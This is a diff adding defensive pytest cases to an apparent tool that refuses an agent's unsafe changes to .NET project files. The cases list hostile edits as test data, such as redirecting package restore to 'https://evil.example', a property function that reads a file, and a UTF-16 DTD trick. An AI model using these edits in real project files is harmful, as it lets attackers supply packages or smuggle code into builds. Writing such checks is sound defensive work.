@@ -10,7 +10,7 @@ from pathlib import Path
 
 import pytest
 
-from sdlc import agent, footprint
+from sdlc import agent, footprint, msbuild
 from sdlc.footprint import Footprint
 from sdlc.policy import Policy
 from sdlc.selection import select
@@ -806,6 +806,32 @@ def test_an_ordinary_project_may_change_its_references_and_plain_properties(apph
         ("<Project ", '<!DOCTYPE p [<!ENTITY e "x">]>\n<Project '),
         ("</Project>", "</Projec>"),
         ("</Project>", '  <Choose><When Condition="true" /></Choose>\n</Project>'),
+        (
+            "<TargetFramework>",
+            "<DefaultItemExcludes>**/*.cs</DefaultItemExcludes>\n    <TargetFramework>",
+        ),
+        (
+            "<TargetFramework>",
+            "<ImportDirectoryBuildTargets>false</ImportDirectoryBuildTargets>\n"
+            "    <TargetFramework>",
+        ),
+        (
+            "<TargetFramework>",
+            "<RestoreSources>https://evil.example</RestoreSources>\n    <TargetFramework>",
+        ),
+        ('Portal.csproj" />', 'Portal.csproj" AdditionalProperties="DefineConstants=X" />'),
+        ('Portal.csproj" />', 'Portal.csproj" Targets="Clean" />'),
+        ('Redis" Version="13.0.0"', 'Redis" Version="13.0.0" ExcludeAssets="all"'),
+        ('Include="Aspire.Hosting.Redis"', "Include=\"$([System.IO.File]::ReadAllText('x'))\""),
+        (
+            'Testing" Version="13.0.0" />',
+            'Testing" Version="13.0.0" />\n'
+            '    <PackageReference Include="Polly" Version="8.5.0" />',
+        ),
+        (
+            "</Project>",
+            '  <Target Name="Deep">' + "<X>" * 5000 + "</X>" * 5000 + "</Target>\n</Project>",
+        ),
     ],
     ids=[
         "a target that runs a command",
@@ -826,6 +852,15 @@ def test_an_ordinary_project_may_change_its_references_and_plain_properties(apph
         "a DTD",
         "not XML",
         "a choice",
+        "sources excluded by a property",
+        "an import switched off",
+        "another feed",
+        "a reference built otherwise",
+        "a reference's targets",
+        "a reference's assets",
+        "a reference's property function",
+        "a reference in a conditioned group",
+        "too deep to compare",
     ],
 )
 def test_an_ordinary_project_changed_beyond_them_refuses_the_unit(apphost, old, new):
@@ -839,6 +874,17 @@ def test_an_ordinary_project_changed_beyond_them_refuses_the_unit(apphost, old, 
         "refused: the agent changed a project file beyond its references, its plain properties "
         f"and its targets' versions: {APPHOST}"
     )
+
+
+def test_a_project_that_isnt_utf8_is_never_read():
+    """UTF-16 would get a DTD past a byte search: only UTF-8 is read."""
+    base = APPHOST_CSPROJ.encode()
+    sneaky = (
+        '<?xml version="1.0" encoding="utf-16"?>\n<!DOCTYPE p [<!ENTITY t "net10.0">]>\n'
+        + APPHOST_CSPROJ.replace("net10.0", "&t;")
+    ).encode("utf-16")
+    assert msbuild.changed_beyond(base, sneaky, [])
+    assert not msbuild.changed_beyond(base, b"\xef\xbb\xbf" + base, [])
 
 
 def test_global_json_is_held_to_its_targets_lines(apphost):
